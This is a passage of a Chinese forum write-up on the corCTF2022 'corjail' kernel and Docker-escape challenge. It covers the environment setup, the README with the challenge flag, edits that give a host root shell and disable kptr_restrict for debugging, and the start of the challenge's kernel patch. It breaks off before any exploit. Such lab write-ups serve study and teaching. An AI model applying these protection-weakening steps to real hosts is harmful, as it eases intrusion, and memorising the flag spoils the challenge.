+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>10471 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="0 次">
+    <dt>违规</dt>
+    <dd>0 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2022-7-21</dd>
+</dl>
+<ul class="xl xl2 o cl">
+<li class="addflw">
+<a href="home.php?mod=spacecp&amp;ac=follow&amp;op=add&amp;hash=016523f8&amp;fuid=1925045" id="followmod_1925045" title="收听TA" class="xi2" onclick="showWindow('followmod', this.href, 'get', 0);">收听TA</a>
+</li>
+</ul>
+<nav class="toc toc-side relative z-1 transition--300 absolute" id="markdown_toc_48365861"></nav></div>
+</td>
+<td class="plc">
+<div class="pi">
+<div id="fj" class="y">
+<label class="z">电梯直达</label>
+<input type="text" class="px p_fre z" size="2" onkeyup="$('fj_btn').href='forum.php?mod=redirect&ptid=1849189&authorid=0&postno='+this.value" onkeydown="if(event.keyCode==13) {window.location=$('fj_btn').href;return false;}" title="跳转到指定楼层" />
+<a href="javascript:;" id="fj_btn" class="z" title="跳转到指定楼层"><img src="https://static.52pojie.cn/static/image/common/fj_btn.png" alt="跳转到指定楼层" class="vm" /></a>
+</div>
+<strong>
+<a href="thread-1849189-1-1.html"   id="postnum48365861" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<font color=red><b>楼主</b></font></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon48365861" src="https://static.52pojie.cn/static/image/common/online_member.gif" />
+<span class="res-author"><a href="home.php?mod=space&amp;uid=1925045" target="_blank" class="xi2">peiwithhao</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</span><em id="authorposton48365861"><span class="poston">发表于</span> 2023-10-27 00:34</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1849189&amp;page=1&amp;authorid=1925045" rel="nofollow">只看该作者</a>
+<span class="none"><img src="https://static.52pojie.cn/static/image/common/arw_r.gif" class="vm" alt="回帖奖励" /></span>
+<span class="pipe show">|</span><a href="forum.php?mod=viewthread&amp;tid=1849189&amp;extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;ordertype=1" rel="nofollow" class="show">倒序浏览</a>
+</div>
+</div>
+</div><div class="pct"><style type="text/css">.pcb{margin-right:0}</style><div class="pcb">
+ 
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48365861">
+<div class="parsedown-markdown"><h2 id="48365861_corctf2022-corjail">corCTF2022-corjail</h2>
+<p>出题人D3V17关于本题的文章在<a rel="nofollow noopener" href="https://syst3mfailure.io/corjail/" target="_blank" rel="noopener noreferrer nofollow">这里</a></p>
+<p>由于这是本人第一次写有关于Linux kernel+Docker escape的题型，所以下面会尽可能详细的写下解题步骤</p>
+<p>首先是给出第一次启动的图，十分的炫酷捏</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/8326cffc1e178a82f6fd2794b003738da877e8c5.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h2 id="48365861_0x00-题目结构分析">0x00 题目结构分析</h2>
+<pre><code>./
+├── README.md
+└── task
+&nbsp; &nbsp; ├── build
+&nbsp; &nbsp; │&nbsp; &nbsp;├── build_image.sh
+&nbsp; &nbsp; │&nbsp; &nbsp;├── build_kernel.sh
+&nbsp; &nbsp; │&nbsp; &nbsp;├── coros
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;└── files
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── bin
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;├── init
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;└── jail
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── config
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;├── init.service
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;├── motd
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;└── serial-getty@.service
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── docker
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;├── Dockerfile
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;├── image
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;└── image.tar.gz
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; │&nbsp; &nbsp;└── seccomp.json
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── flag.txt
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; └── module
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;├── cormon.ko
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;├── modules.dep
+&nbsp; &nbsp; │&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;└── modules.dep.bin
+&nbsp; &nbsp; │&nbsp; &nbsp;└── kernel
+&nbsp; &nbsp; │&nbsp; &nbsp;&nbsp; &nbsp; └── patch
+&nbsp; &nbsp; ├── chall
+&nbsp; &nbsp; │&nbsp; &nbsp;├── bzImage
+&nbsp; &nbsp; │&nbsp; &nbsp;├── cormon.ko
+&nbsp; &nbsp; │&nbsp; &nbsp;├── run_challenge.sh
+&nbsp; &nbsp; │&nbsp; &nbsp;└── seccomp.json
+&nbsp; &nbsp; └── flag-license-website
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;├── app
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;├── app.py
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;├── encryption.py
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;├── requirements.txt
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;├── static
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── css
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── 1d2e0db7bdadca0cdc47367126aadc25.css
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── 20cc687b2730725b9aac594e2a77819c.css
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;└── 38ec85f45423ec52e9d1f2f778e847ed.css
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── images
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── 639ea56cc818bb6c6388719b4bdd1c7a.png
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── 7c6877ac5a9ca7acdcde196ed91c6799.png
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── bb5851739df3c7426a0686449cb04974.png
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;├── d4275f26e6700049f85155adda41c9a1.jpg
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;└── favicon.ico
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;└── js
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; └── efbd3bc838f31c807a42211a4bce2cd2.js
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;└── templates
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── index.html
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; ├── result.html
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;│&nbsp; &nbsp;&nbsp; &nbsp; └── unlock.html
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;├── docker-compose.yml
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;└── Dockerfile
+
+18 directories, 38 files
+</code></pre>
+<p>可以看到文件结构还是十分的复杂，首先我们所要做的事情就是听人劝吃饱饭，先读读 <code>README.md</code></p>
+<pre><code>Solves: 1
+
+Author: D3v17
+
+Description:
+
+Containerized environments are no longer a safe place.
+Evil hackers continue to refine their secret techniques to bypass modern kernel protectons.
+CoRJail, as part of CoROS, is designed to stop them!
+
+With CoRJail, several dangerous syscalls, like msgsnd/msgrcv, are blocked by custom seccomp filters.
+Syscall usage is constantly monitored with CoRMon, so that kernel exploit patterns can rapidly be detected.
+
+Try the default CoRMon filter with `cat /proc_rw/cormon` and monitor syscall usage like a boss!
+Still not satisfied? Set a custom filter with `echo -n 'sys_msgsnd,sys_msgrcv' &gt; /proc_rw/cormon`.
+
+Wanna access all the other CoROS features? Buy a CoR SaaS License for only $31337.00/mo!
+Hackers' days are numbered!
+
+Flag: `corctf{C0R_J4!L_H@S_B33N_PWN3D_991cd43a402cda6c}`
+</code></pre>
+<p>出题者 <code>D3v17</code>跟 <code>BitsByWill</code>师傅好像经常成对在corctf贡献例题，tql</p>
+<p>话说回来，上面这段话给了我们的信息是可以通过 <code>echo -n 'sys_msgsnd,sys_msgrcv' &gt; /proc_rw/cormo</code>来修改我们的 <code>Cormon filter</code>,该过滤器检测了我们使用系统调用的一些简单信息，这在之后我们再来讨论，先说会题目环境的问题</p>
+<p>由于本人在docker领域仍是一个新的不能再新手，所以在看到题目给出的文件结构是十分难绷的</p>
+<p>
+<ignore_js_op>
+
+<img aid="2663436" src="https://static.52pojie.cn/static/image/common/none.gif" zoomfile="https://attach.52pojie.cn/forum/202312/12/172400pbgyglcp8eln2lke.jpg" file="https://attach.52pojie.cn/forum/202312/12/172400pbgyglcp8eln2lke.jpg" class="zoom" onclick="zoom(this, this.src, 0, 0, 0)" width="1005" id="aimg_2663436" inpost="1" />
+
+<div class="tip tip_4 aimg_tip" id="aimg_2663436_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>2.jpg</strong> <em class="xg1">(46.77 KB, 下载次数: 1)</em></p>
+<p>
+<a href="forum.php?mod=attachment&amp;aid=MjY2MzQzNnw5MGViMjhjMnwxNzk3NzkyNTI2fDIxMDAwNDZ8MTg0OTE4OQ%3D%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+</p>
+
+<p class="xg1 y">2023-12-12 17:24 上传</p>
+
+</div>
+<div class="tip_horn"></div>
+</div>
+
+</ignore_js_op>
+</p>
+<p>扭头可以看到唯一十分熟悉的是 <code>chall/</code>目录下的文件，这里第一时间查看他的 <code>run_challenge.sh</code></p>
+<p>如下：</p>
+<pre><code>#!/bin/sh
+qemu-system-x86_64 \
+&nbsp; &nbsp; -m 1G \
+&nbsp; &nbsp; -nographic \
+&nbsp; &nbsp; -no-reboot \
+&nbsp; &nbsp; -kernel bzImage \
+&nbsp; &nbsp; -append "console=ttyS0 root=/dev/sda quiet loglevel=3 rd.systemd.show_status=auto rd.udev.log_level=3 oops=panic panic=-1 net.ifnames=0 pti=on" \
+&nbsp; &nbsp; -hda coros.qcow2 \
+&nbsp; &nbsp; -snapshot \
+&nbsp; &nbsp; -monitor /dev/null \
+&nbsp; &nbsp; -cpu qemu64,+smep,+smap,+rdrand \
+&nbsp; &nbsp; -smp cores=4 \
+&nbsp; &nbsp; --enable-kvm
+</code></pre>
+<p>可以看到其中也是使用到了一个拷在硬盘上的文件系统 <code>coros.qcow2</code>，在出题人的github上也说明由于过于庞大所以我们需要自己使用 <code>build/build_image.sh</code>来进行构建，</p>
+<p>同样的我们在 <code>build</code>文件目录下也看到了一个 <code>build_kernel.sh</code>的脚本，可以使用他来编译内核，但在编译的过程当中可能会出现SSL报错问题，并且由于是单核编译所以慢的不能再慢，因此这里给出的解决办法是将编译选项 <code>MODULE_SIG_ALL</code>取消选择即可。</p>
+<p>要查询给定硬盘上的文件系统，我们需要首先将其挂载再我们的某个硬盘设备下，这里给出挂载/卸载脚本</p>
+<pre><code>### mount.bash
+#!/bin/bash
+set -eu
+
+MNTPOINT=/tmp/hoge
+QCOW=$(realpath "${PWD}"/../build/coros/coros.qcow2)
+
+sudo modprobe nbd max_part=8
+mkdir -p $MNTPOINT
+sudo qemu-nbd --connect=/dev/nbd0 "$QCOW"
+sudo fdisk -l /dev/nbd0
+sudo mount /dev/nbd0 $MNTPOINT
+
+### umount.bash
+#!/bin/bash
+
+set -eu
+MNTPOINT=/tmp/hoge
+
+sudo umount $MNTPOINT || true
+sudo qemu-nbd --disconnect /dev/nbd0
+sudo rmmod nbd</code></pre>
+<p>我们在挂载的文件系统当中查看 <code>etc/inittab</code>文件，该文件内进行了运行级别的配置</p>
+<pre><code>T0:23:respawn:/sbin/getty -L ttyS0 115200 vt100</code></pre>
+<p>然后通过 <code>/etc/systemd/system/init.service</code>来查看 服务进程</p>
+<pre><code>[Unit]
+Description=Initialize challenge
+
+[Service]
+Type=oneshot
+ExecStart=/usr/local/bin/init
+
+[Install]
+WantedBy=multi-user.target</code></pre>
+<p>然后我们来看其中的服务条目，查看 <code>ExecStart</code>所对应的 <code>/usr/local/bin/init</code>脚本</p>
+<pre><code>#!/bin/bash
+
+USER=user
+
+FLAG=$(head -n 100 /dev/urandom | sha512sum | awk '{printf $1}')
+
+useradd --create-home --shell /bin/bash $USER
+
+echo "export PS1='\[\033[01;31m\]\u@CoROS\[\033[00m\]:\[\033[01;34m\]\w\[\033[00m\]# '"&nbsp;&nbsp;&gt;&gt; /root/.bashrc
+echo "export PS1='\[\033[01;35m\]\u@CoROS\[\033[00m\]:\[\033[01;34m\]\w\[\033[00m\]\$ '" &gt;&gt; /home/$USER/.bashrc
+
+chmod -r 0700 /home/$USER
+
+mv /root/temp /root/$FLAG
+chmod 0400 /root/$FLAG</code></pre>
+<p>其中大概含义是首先创建一个名叫user的普通用户，然后给了我们一个好看的shell提示符:)，之后将flag设置为root权限，在这之后我们查看 <code>etc/passwd</code></p>
+<pre><code>root:x:0:0:root:/root:/usr/local/bin/jail
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+.......</code></pre>
+<p>我们再进一步查看root用户的shell <code>usr/local/bin/jail</code>,如下：</p>
+<pre><code>#!/bin/bash
+
+echo -e '[\033[5m\e[1;33m!\e[0m] Spawning a shell in a CoRJail...'
+/usr/bin/docker run -it --user user --hostname CoRJail --security-opt seccomp=/etc/docker/corjail.json -v /proc/cormon:/proc_rw/cormon:rw corcontainer
+/usr/sbin/poweroff -f
+</code></pre>
+<p>这里最终发现整体结构是启动了root的 shell后是首先调用 <code>docker</code>来构建了一个容器然后关闭自身，在那之后我们起的虚拟环境就是处于该docker容器当中，这一点搞懂了十分舒畅 :^)</p>
+<p>因此这里我们可以直接修改其中要素，将上面的文件修改为</p>
+<pre><code>#!/bin/bash
+
+echo -e '[\033[5m\e[1;33m!\e[0m] Spawning a shell in a CoRJail...'
+#/usr/bin/docker run -itd --user user --hostname CoRJail --security-opt seccomp=/etc/docker/corjail.json -v /proc/cormon:/proc_rw/cormon:rw corcontainer
+/bin/bash
+/usr/sbin/poweroff -f</code></pre>
+<p>这样我们就可以将docker容器在后台运行然后得到一个 <strong>真正的本地root权限shell，而并非在docker当中</strong>，在其中我们使用 <code>docker images</code>来查看docker镜像情况</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/9345d688d43f8794b8c7131a941b0ef41bd53acd.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>我们发现其中有两个容器镜像是在 <code>usr/local/bin/jail</code>之前就已经存在,那么他们是从哪儿来的呢，我们查看 <code>build_image.sh</code>文件，也就是我们获取该文件系统镜像的脚本，其中有一部分如下：</p>
+<pre><code class="language-build_image.sh"># Copy docker image
+tar -xzvf coros/files/docker/image/image.tar.gz -C coros/files/docker
+cp -rp coros/files/docker/var/lib/docker $FS/var/lib/
+rm -rf coros/files/docker/var&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;</code></pre>
+<p>这里为了方便我们之后漏洞调试的工作，所以我们此时将其启动脚本修改为如下部分</p>
+<pre><code class="language-usr/local/bin/jail">#!/bin/bash
+
+echo -e '[\033[5m\e[1;33m!\e[0m] Spawning a shell in a CoRJail...'
+cp /exploit /home/user || echo "[!] exploit not found, skipping"
+chown -R user:user /home/user
+echo 0 &gt; /proc/sys/kernel/kptr_restrict
+/usr/bin/docker run -it --user root \
+&nbsp;&nbsp;--hostname CoRJail \
+&nbsp;&nbsp;--security-opt seccomp=/etc/docker/corjail.json \
+&nbsp;&nbsp;--add-cap CAP_SYSLOG \
+&nbsp;&nbsp;-v /proc/cormon:/proc_rw/cormon:rw \
+&nbsp;&nbsp;-v /home/user/:/home/user/host \
+&nbsp;&nbsp;corcontainer
+/usr/sbin/poweroff -f</code></pre>
+<p>下面按照行号来讲解</p>
+<p>第四行，在我们挂载的文件系统当中创建的 <code>exploit</code>文件复制到 <code>home/user</code>文件目录下</p>
+<p>第五行，修改该目录下的用户以及用户组所有权(</p>
+<p>第六行，这里普及一下相关知识，这里主要是查看proc文件的官方手册</p>
+<pre><code class="language-text">The value in this file determines whether kernel addresses are exposed via /proc files and other interfaces.&nbsp; &nbsp;A&nbsp;&nbsp;value&nbsp;&nbsp;of&nbsp;&nbsp;0&nbsp;&nbsp;in&nbsp;&nbsp;this file imposes no restrictions.&nbsp;&nbsp;If the value is 1, kernel pointers printed using the %pK format specifier will be replaced with zeros unless the user&nbsp;&nbsp;has the&nbsp;&nbsp;CAP_SYSLOG&nbsp;&nbsp;capability.&nbsp; &nbsp;If&nbsp;&nbsp;the&nbsp;&nbsp;value is 2, kernel pointers printed using the %pK format specifier will be replaced with zeros regardless of the user's capabilities.&nbsp; &nbsp;The&nbsp;&nbsp;initial&nbsp;&nbsp;default&nbsp;&nbsp;value for this file was 1, but the default was changed to 0 in Linux 2.6.39.&nbsp;&nbsp;Since Linux 3.4, only users with the CAP_SYS_ADMIN capability can change the value in this file.</code></pre>
+<p>这里不放中文是有可能翻译过来损失了原本的含义，所以这里仅给出原文和个人的见解</p>
+<p>如果该值为0，则不产生任何影响，如果该值为1，则使用 <code>%pK</code>格式化打印的内核指针将会替换为0，在这种情况下用户也可以将所属用户空间的标志位设置有 <code>CAP_SYSLOG</code>来进行绕过。而如果该值为2，则即使用户设置了 <code>CAP_SYSLOG</code>也会将内核指针地址置0.</p>
+<p>第七行，为该容器添加 <code>CAP_SYSLOG</code>用户空间标志</p>
+<p>第十一行，十二行，从根文件系统绑定用户目录到docker容器</p>
+<p>在这之后我们就可以方便的以root来查看我们的符号表，如下：</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/2f738bd4b31c8701f8c7f3d2617f9e2f0708ff95.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>除此之外，smallkirby师傅的博客中推荐了一下其自行实现的一个<a rel="nofollow noopener" href="https://github.com/smallkirby/lysithea" target="_blank" rel="noopener noreferrer nofollow">小工具</a>，它可以更加方便我们的内核环境的相关信息获取虽然本人并没有在本题来使用他，这里先记录一下</p>
+<h2 id="48365861_0x01-漏洞模块逆向">0x01 漏洞模块逆向</h2>
+<h3 id="48365861_1.杂项">1.杂项</h3>
+<p>在题目所给文件当中给出了 <code>build/kernel/patch</code>文件</p>
+<pre><code class="language-diff">diff -ruN a/arch/x86/entry/syscall_64.c b/arch/x86/entry/syscall_64.c
+--- a/arch/x86/entry/syscall_64.c&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-06-29 08:59:54.000000000 +0200
++++ b/arch/x86/entry/syscall_64.c&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-07-02 12:34:11.237778657 +0200
+@@ -17,6 +17,9 @@
+
+ #define __SYSCALL_64(nr, sym) [nr] = __x64_##sym,
+
++DEFINE_PER_CPU(u64 [NR_syscalls], __per_cpu_syscall_count);
++EXPORT_PER_CPU_SYMBOL(__per_cpu_syscall_count);
++
+ asmlinkage const sys_call_ptr_t sys_call_table[__NR_syscall_max+1] = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;/*
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; * Smells like a compiler bug -- it doesn't work
+diff -ruN a/arch/x86/include/asm/syscall_wrapper.h b/arch/x86/include/asm/syscall_wrapper.h
+--- a/arch/x86/include/asm/syscall_wrapper.h&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-06-29 08:59:54.000000000 +0200
++++ b/arch/x86/include/asm/syscall_wrapper.h&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-07-02 12:34:11.237778657 +0200
+@@ -245,7 +245,7 @@
+&nbsp;&nbsp;* SYSCALL_DEFINEx() -- which is essential for the COND_SYSCALL() and SYS_NI()
+&nbsp;&nbsp;* macros to work correctly.
+&nbsp;&nbsp;*/
+-#define SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
++#define __SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;SYSCALL_METADATA(_##sname, 0);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;static long __do_sys_##sname(const struct pt_regs *__unused);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;__X64_SYS_STUB0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
+diff -ruN a/include/linux/syscalls.h b/include/linux/syscalls.h
+--- a/include/linux/syscalls.h&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-06-29 08:59:54.000000000 +0200
++++ b/include/linux/syscalls.h&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2022-07-02 12:34:11.237778657 +0200
+@@ -82,6 +82,7 @@
+ #include &lt;linux/key.h&gt;
+ #include &lt;linux/personality.h&gt;
+ #include &lt;trace/syscall.h&gt;
++#include &lt;asm/syscall.h&gt;
+
+ #ifdef CONFIG_ARCH_HAS_SYSCALL_WRAPPER
+ /*
+@@ -202,8 +203,8 @@
+ }
+ #endif
+
+-#ifndef SYSCALL_DEFINE0
+-#define SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++#ifndef __SYSCALL_DEFINE0
++#define __SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;SYSCALL_METADATA(_##sname, 0);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;asmlinkage long sys_##sname(void);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ALLOW_ERROR_INJECTION(sys_##sname, ERRNO);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
+@@ -219,9 +220,41 @@
+
+ #define SYSCALL_DEFINE_MAXARGS&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;6
+
+-#define SYSCALL_DEFINEx(x, sname, ...)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
+-&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_METADATA(sname, x, __VA_ARGS__)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
+-&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__SYSCALL_DEFINEx(x, sname, __VA_ARGS__)
++DECLARE_PER_CPU(u64[], __per_cpu_syscall_count);
++
++#define SYSCALL_COUNT_DECLAREx(sname, x, ...) \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static inline long __count_sys##sname(__MAP(x, __SC_DECL, __VA_ARGS__));
++
++#define __SYSCALL_COUNT(syscall_nr) \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;this_cpu_inc(__per_cpu_syscall_count[(syscall_nr)])
++
++#define SYSCALL_COUNT_FUNCx(sname, x, ...)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
